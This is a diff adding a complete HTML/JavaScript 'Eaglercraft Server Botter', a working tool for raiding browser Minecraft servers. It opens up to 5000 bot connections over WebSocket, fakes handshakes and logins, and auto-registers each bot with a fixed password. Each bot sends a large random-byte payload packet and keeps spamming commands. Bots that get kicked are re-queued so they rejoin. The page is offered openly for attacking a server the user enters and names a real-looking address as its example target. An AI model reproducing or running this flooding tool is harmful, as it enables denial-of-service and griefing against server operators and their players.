@@ -1,0 +1,468 @@
+<!DOCTYPE html>
+<html style="color-scheme:dark">
+<head>
+<meta charset="utf-8">
+<title>Eaglercraft Server Botter</title>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;600&display=swap" rel="stylesheet">
+<style>
+body { font-family:'Inter',sans-serif; background:#121212; color:#fff; margin:0; padding:2rem; line-height:1.5; }
+h1 { font-size:2rem; margin-bottom:.5rem; }
+h2 { font-weight:300; font-size:.9rem; margin-top:0; margin-bottom:1.5rem; color:#ccc; }
+section { margin-bottom:2rem; }
+input[type=range] { width:100%; }
+input[type=text], input[type=number], textarea { width:100%; padding:.75rem; font-size:1rem; border-radius:8px; border:none; background:#333; color:#fff; box-sizing:border-box; }
+button { width:100%; max-width:300px; height:45px; font-size:1.2rem; border:none; border-radius:8px; background:#000; color:#fff; cursor:pointer; }
+button:hover { background:#1a1a1a; }
+button:disabled { opacity:.5; cursor:not-allowed; }
+#log { background:#222; padding:1rem; border-radius:8px; max-height:400px; overflow-y:auto; font-family:monospace; font-size:.85rem; white-space:pre-wrap; }
+#stats { background:#1a1a1a; padding:.75rem 1rem; border-radius:8px; font-family:monospace; font-size:.85rem; margin-bottom:1rem; display:flex; gap:1.5rem; flex-wrap:wrap; }
+.section-title { font-weight:600; margin-bottom:.5rem; }
+.container { display:flex; flex-direction:column; gap:1rem; }
+.row { display:flex; gap:1rem; flex-wrap:wrap; }
+.row > div { flex:1; min-width:200px; }
+.log-controls { display:flex; align-items:center; gap:1rem; flex-wrap:wrap; margin-bottom:.5rem; }
+.log-controls label { display:flex; align-items:center; gap:.5rem; font-size:.9rem; cursor:pointer; }
+.log-controls button { width:auto; height:auto; padding:.4rem .8rem; font-size:.85rem; }
+#spam-list { display:flex; flex-direction:column; gap:.5rem; }
+.spam-row { display:flex; gap:.5rem; align-items:center; }
+.spam-row input.cmd { flex:2; }
+.spam-row input.num { flex:0 0 110px; }
+.spam-row button { flex:0 0 auto; width:auto; height:auto; padding:.5rem .8rem; font-size:.9rem; background:#400; }
+#addSpam { width:auto; height:auto; padding:.5rem 1rem; font-size:.9rem; background:#1a1a1a; }
+</style>
+</head>
+<body>
+<h1>Eaglercraft server botter</h1>
+<h2>Made by: keact, websocket and skslash</h2>
+
+<section>
+<div class="container">
+  <div>
+    <div class="section-title">Accounts <span id="accountsn">[1200]</span></div>
+    <input type="range" id="accounts" min="1" max="5000" value="1200">
+  </div>
+  <div>
+    <div class="section-title">Server Address (wss://)</div>
+    <input id="addr" placeholder="wss://strengthnetwork.org">
+  </div>
+  <div>
+    <div class="section-title">Username Base (optional)</div>
+    <input id="username" value="">
+  </div>
+  <div class="row">
+    <div>
+      <div class="section-title">Join delay (ms)</div>
+      <input id="delay" type="number" min="0" step="50" value="100">
+    </div>
+    <div>
+      <div class="section-title">Payload size (KB)</div>
+      <input id="payloadkb" type="number" min="1" step="64" value="32">
+    </div>
+  </div>
+
+  <div>
+    <div class="section-title">Spam commands (cmd / min ms / max ms)</div>
+    <div id="spam-list"></div>
+    <button id="addSpam">+ Add command</button>
+  </div>
+
+  <div style="margin-top:1rem; display:flex; gap:1rem; flex-wrap:wrap;">
+    <button id="run">Start Raid</button>
+    <button id="stop" style="background:#400;">Stop</button>
+  </div>
+</div>
+</section>
+
+<section>
+<div id="stats">
+  <span>🟢 Connected: <b id="s-joined">0</b></span>
+  <span>🟡 Pending: <b id="s-pending">0</b></span>
+  <span>🔴 Failed: <b id="s-failed">0</b></span>
+  <span>⏱️ Time: <b id="s-time">0.0s</b></span>
+</div>
+
+<div class="log-controls">
+  <label>
+    <input type="checkbox" id="verbose" checked>
+    Verbose logs
+  </label>
+  <button id="clearLog">Clear log</button>
+</div>
+
+<div id="log"></div>
+</section>
+
+<script>
+// ====== Elements ======
+const logEl = document.getElementById('log');
+const accountsn = document.getElementById('accountsn');
+const accountsSlider = document.getElementById('accounts');
+const addrEl = document.getElementById('addr');
+const usernameEl = document.getElementById('username');
+const delayEl = document.getElementById('delay');
+const payloadKbEl = document.getElementById('payloadkb');
+const runBtn = document.getElementById('run');
+const stopBtn = document.getElementById('stop');
+const verboseEl = document.getElementById('verbose');
+const clearLogBtn = document.getElementById('clearLog');
+const spamListEl = document.getElementById('spam-list');
+const addSpamBtn = document.getElementById('addSpam');
+
+const sJoined = document.getElementById('s-joined');
+const sPending = document.getElementById('s-pending');
+const sFailed = document.getElementById('s-failed');
+const sTime = document.getElementById('s-time');
+
+// Show JS errors in the log panel
+window.onerror = (msg, src, line, col) => {
+  const t = new Date().toISOString().substring(11,23);
+  logEl.textContent += `[${t}] JS ERROR: ${msg} (${src}:${line}:${col})\n`;
+  logEl.scrollTop = logEl.scrollHeight;
+};
+
+// ====== Constants ======
+const HANDSHAKE = new Uint8Array([
+  1,2,0,3,0,2,0,3,0,4,0,1,1,84,16,69,97,103,108,101,114,99,114,97,102,116,
+  32,49,46,49,50,2,117,50,0
+]);
+const BOT_PASSWORD = 'HelloHello67Aura';
+const PAYLOAD_HEAD = [0x09,0x08,0x4D,0x43,0x7C,0x42,0x72,0x61,0x6E,0x64,0x6F,0x65,0x61,0x67,0x6C,0x65,0x72];
+const DEFAULT_PAYLOAD_KB = 32;
+const DEFAULT_JOIN_DELAY_MS = 100;
+const DEFAULT_SPAM = [
+  { cmd: '/baltop', min: 300, max: 1000 },
+  { cmd: '/rtp',    min: 500, max: 1200 }
+];
+
+// ====== Global state ======
+let running = false;
+let joinQueue = [];
+let activePlayers = new Map(); // i -> { ws, username, timers: [] }
+let joinTimer = null;
+let config = {
+  url: null, count: 0, concurrency: 50, base: '',
+  delayMs: DEFAULT_JOIN_DELAY_MS,
+  spam: DEFAULT_SPAM,
+  payloadKb: DEFAULT_PAYLOAD_KB,
+  payload: null
+};
+let joined = 0, pending = 0, failed = 0, startTime = 0, timer = null;
+
+// ====== Utilities ======
+function genUsername(i, base) {
+  const chars = 'abcdefghijklmnopqrstuvwxyz0123456789';
+  let n = (base||'') + i.toString(36);
+  while (n.length < 16) n += chars[Math.floor(Math.random()*chars.length)];
+  return n.substring(0,16);
+}
+function buildHandshake(u){
+  const p = new Uint8Array(52);
+  p.set(HANDSHAKE, 0);
+  p[35] = 16;
+  const ub = new TextEncoder().encode(u);
+  for (let i = 0; i < 16 && i < ub.length; i++) p[36+i] = ub[i];
+  return p.buffer;
+}
+function buildLogin(u){
+  const ub = new TextEncoder().encode(u);
+  const m = new Uint8Array(1+1+ub.length+11);
+  m[0]=0x04;
+  m[1]=ub.length;
+  m.set(ub, 2);
+  const tail = [0x07,0x64,0x65,0x66,0x61,0x75,0x6c,0x74,0x00,0x01,0x00];
+  m.set(tail, ub.length+2);
+  return m.buffer;
+}
+function chatPacket(t){
+  const tb = new TextEncoder().encode(t);
+  const p = new Uint8Array(2+tb.length);
+  p[0]=0x02;
+  p[1]=tb.length & 0xFF;
+  p.set(tb, 2);
+  return p.buffer;
+}
+function sendChat(ws,t){
+  if (ws.readyState === WebSocket.OPEN) ws.send(chatPacket(t));
+}
+function buildPayload(sizeKb) {
+  const size = Math.max(1, Math.floor(sizeKb)) * 1024;
+  const buf = new Uint8Array(size);
+  for (let i = 0; i < PAYLOAD_HEAD.length && i < size; i++) buf[i] = PAYLOAD_HEAD[i];
+  for (let i = PAYLOAD_HEAD.length; i < size; i++) buf[i] = Math.floor(Math.random()*255);
+  return buf;
+}
+
+// ====== Log and stats ======
+accountsSlider.oninput = () => { accountsn.innerText = '[' + accountsSlider.value + ']'; };
+
+function log(msg) {
+  if (!verboseEl.checked) return;
+  const t = new Date().toISOString().substring(11,23);
+  logEl.textContent += `[${t}] ${msg}\n`;
+  logEl.scrollTop = logEl.scrollHeight;
+}
+clearLogBtn.onclick = () => { logEl.textContent = ''; };
+
+function updateStats() {
+  sJoined.textContent = joined;
+  sPending.textContent = pending;
+  sFailed.textContent = failed;
+  if (startTime) sTime.textContent = ((Date.now()-startTime)/1000).toFixed(1) + 's';
+}
+
+// ====== Spam command editor ======
+function addSpamRow(cmd = '/baltop', min = 3000, max = 8000) {
+  const row = document.createElement('div');
+  row.className = 'spam-row';
+  row.innerHTML = `
+    <input class="cmd" type="text" value="${cmd.replace(/"/g,'&quot;')}" placeholder="/command">
+    <input class="num" type="number" min="0" step="100" value="${min}" placeholder="min ms">
+    <input class="num" type="number" min="0" step="100" value="${max}" placeholder="max ms">
+    <button title="Remove">✕</button>
+  `;
+  row.querySelector('button').onclick = () => row.remove();
+  spamListEl.appendChild(row);
+}
+function getSpamCommands() {
+  const out = [];
+  for (const row of spamListEl.querySelectorAll('.spam-row')) {
+    const cmd = row.querySelector('.cmd').value.trim();
+    const min = parseInt(row.querySelectorAll('.num')[0].value, 10);
+    const max = parseInt(row.querySelectorAll('.num')[1].value, 10);
+    if (!cmd) continue;
+    const a = Math.max(0, isNaN(min) ? 0 : min);
+    const b = Math.max(a, isNaN(max) ? a : max);
+    out.push({ cmd, min: a, max: b });
+  }
+  return out;
+}
+addSpamRow('/baltop',        3000, 8000);
+addSpamRow('/server server', 5000, 12000);
+addSpamRow('/warp crates',   4000, 10000);
+addSpamRow('/spawn',         6000, 15000);
+addSpamBtn.onclick = () => addSpamRow('', 3000, 8000);
+
+function normalizeSpam(input) {
+  if (!Array.isArray(input) || input.length === 0) return DEFAULT_SPAM.slice();
+  const out = [];
+  for (const item of input) {
+    if (!item || typeof item.cmd !== 'string') continue;
+    const cmd = item.cmd.trim();
+    if (!cmd) continue;
+    let min = Number(item.min);
+    let max = Number(item.max);
+    if (!isFinite(min) || min < 0) min = 0;
+    if (!isFinite(max) || max < min) max = min;
+    out.push({ cmd, min, max });
+  }
+  return out.length ? out : DEFAULT_SPAM.slice();
+}
+
+// ====== Per-player spam ======
+function scheduleSpam(i, ws, username, spec) {
+  const delay = spec.min + Math.random() * (spec.max - spec.min);
+  const timer = setTimeout(() => {
+    if (!running || ws.readyState !== WebSocket.OPEN) return;
+    sendChat(ws, spec.cmd);
+    const entry = activePlayers.get(i);
+    if (entry && entry.ws === ws) {
+      entry.timers.push(scheduleSpam(i, ws, username, spec));
+    }
+  }, delay);
+  return timer;
+}
+function startSpam(i, ws, username) {
+  const timers = [];
+  for (const spec of config.spam) timers.push(scheduleSpam(i, ws, username, spec));
+  return timers;
+}
+function stopSpam(i) {
+  const entry = activePlayers.get(i);
+  if (entry && entry.timers) {
+    for (const t of entry.timers) clearTimeout(t);
+    entry.timers = [];
+  }
+}
+
+// ====== Join queue ======
+function enqueueJoin(i) { joinQueue.push(i); }
+function tryNextJoin() {
+  if (!running) return;
+  if (joinQueue.length === 0) return;
+  const i = joinQueue.shift();
+  connect(i);
+}
+function startJoinTimer() {
+  if (joinTimer) return;
+  joinTimer = setInterval(tryNextJoin, config.delayMs);
+}
+function stopJoinTimer() {
+  if (joinTimer) { clearInterval(joinTimer); joinTimer = null; }
+}
+
+// ====== Bot connection ======
+function connect(i, attempt = 0) {
+  if (!running) return;
+
+  const username = genUsername(i, config.base);
+  let ws;
+  let phase = 'start';
+  let joinedOk = false;
+  let closedByUs = false;
+  let finished = false;
+
+  const fail = (reason) => {
+    if (finished) return;
+    finished = true;
+    failed++; pending = Math.max(0, pending - 1);
+    updateStats();
+    log(`✗ ${username} failed: ${reason}`);
+    try { closedByUs = true; ws.close(); } catch (_) {}
+    if (!joinedOk && running) enqueueJoin(i);
+  };
+
+  try {
+    ws = new WebSocket(config.url);
+  } catch (e) {
+    fail('connect: ' + e.message);
+    return;
+  }
+  ws.binaryType = 'arraybuffer';
+
+  const timeout = setTimeout(() => fail('timeout 10s without joining'), 10000);
+
+  ws.onopen = () => {
+    ws.send(buildHandshake(username));
+    phase = 'handshake';
+  };
+
+  ws.onmessage = (ev) => {
+    const buf = new Uint8Array(ev.data);
+    if (buf.length === 0) return;
+
+    if (buf[0] === 0xFF) { fail('rate limit (0xFF)'); return; }
+
+    if (phase === 'handshake' && buf[0] === 2) {
+      phase = 'login';
+      if (ws.readyState === WebSocket.OPEN) ws.send(buildLogin(username));
+      return;
+    }
+
+    if (phase === 'login') {
+      phase = 'in';
+      if (ws.readyState === WebSocket.OPEN) {
+        ws.send(new Uint8Array([
+          0x07,0x03,0x07,0x73,0x6b,0x69,0x6e,0x5f,0x76,0x32,0x00,0x05,0x00,0x00,0x00,0x00,
+          0x0e,0x0d,0x62,0x72,0x61,0x6e,0x64,0x5f,0x75,0x75,0x69,0x64,0x5f,0x76,0x31,0x00,
+          0x10,0x52,0x2b,0x2c,0xe5,0xc9,0xb9,0x36,0xcf,0xbe,0x7c,0x5d,0x90,0xf5,0x5e,0x63,
+          0x1a,0x07,0x63,0x61,0x70,0x65,0x5f,0x76,0x31,0x00,0x05,0x01,0x00,0x00,0x00,0x00
+        ]).buffer);
+        ws.send(new Uint8Array([0x08]).buffer);
+      }
+
+      setTimeout(() => { if (ws.readyState === WebSocket.OPEN) sendChat(ws, '/nlogin click notification 1 2'); }, 100);
+      setTimeout(() => {
+        if (ws.readyState === WebSocket.OPEN) {
+          sendChat(ws, `/register ${BOT_PASSWORD} ${BOT_PASSWORD}`);
+          sendChat(ws, `/Register ${BOT_PASSWORD} ${BOT_PASSWORD}`);
+        }
+      }, 200);
+
+      setTimeout(() => {
+        if (ws.readyState === WebSocket.OPEN) {
+          ws.send(new Uint8Array([0x04,0x05,0x65,0x6e,0x5f,0x55,0x53,0x03,0x00,0x01,0x7f,0x01]).buffer);
+          if (config.payload) ws.send(config.payload.buffer);
+          log(`→ ${username} sent ${(config.payload ? config.payload.length/1024 : 0)|0}KB payload`);
+        }
+        if (!finished) {
+          finished = true;
+          joinedOk = true;
+          clearTimeout(timeout);
+          joined++; pending = Math.max(0, pending - 1);
+          updateStats();
+          log(`✓ ${username} joined the server`);
+          activePlayers.set(i, { ws, username, timers: [] });
+          activePlayers.get(i).timers = startSpam(i, ws, username);
+        }
+      }, 500);
+    }
+  };
+
+  ws.onerror = () => { fail('ws error'); };
+
+  ws.onclose = (ev) => {
+    clearTimeout(timeout);
+    stopSpam(i);
+    activePlayers.delete(i);
+    if (closedByUs) return;
+
+    if (joinedOk) {
+      log(`↩ ${username} disconnected (code ${ev.code}), re-queued`);
+      if (running) enqueueJoin(i);
+      return;
+    }
+
+    if (attempt < 2) {
+      const delay = 500 + Math.random() * 1500;
+      setTimeout(() => connect(i, attempt + 1), delay);
+    } else {
+      fail('closed before joining (code ' + ev.code + ')');
+    }
+  };
+}
+
+// ====== Buttons ======
+runBtn.onclick = () => {
+  const url = addrEl.value.trim();
+  if (!url) { log('Enter a server address'); return; }
+
+  const count = parseInt(accountsSlider.value, 10);
+  const concurrency = count; // fixed: no concurrency input in this HTML
+  const delay = Math.max(0, parseInt(delayEl.value, 10));
+  const payloadKb = Math.max(1, parseInt(payloadKbEl.value, 10) || DEFAULT_PAYLOAD_KB);
+  const base = usernameEl.value.trim();
+  const spam = normalizeSpam(getSpamCommands());
+
+  // Reset state
+  running = true;
+  joinQueue = [];
+  activePlayers.clear();
+  joined = 0; pending = count; failed = 0;
+  startTime = Date.now();
+  config = {
+    url, count, concurrency, base,
+    delayMs: delay,
+    spam,
+    payloadKb,
+    payload: buildPayload(payloadKb)
+  };
+
+  logEl.textContent = '';
+  updateStats();
+  clearInterval(timer);
+  timer = setInterval(updateStats, 250);
+
+  log(`Sending ${count} handshakes to ${url} (delay=${delay}ms, payload=${payloadKb}KB, spam=${spam.length} commands)...`);
+
+  for (let i = 0; i < count; i++) enqueueJoin(i);
+  startJoinTimer();
+  runBtn.disabled = true;
+};
+
+stopBtn.onclick = () => {
+  running = false;
+  stopJoinTimer();
+  joinQueue = [];
+  for (const [, entry] of activePlayers) {
+    if (entry.timers) { for (const t of entry.timers) clearTimeout(t); entry.timers = []; }
+    try { entry.ws.close(); } catch (_) {}
+  }
+  activePlayers.clear();
+  config.payload = null;
+  clearInterval(timer);
+  runBtn.disabled = false;
+  log('Stop: all bots closed');
+};
+</script>
+</body>
+</html>
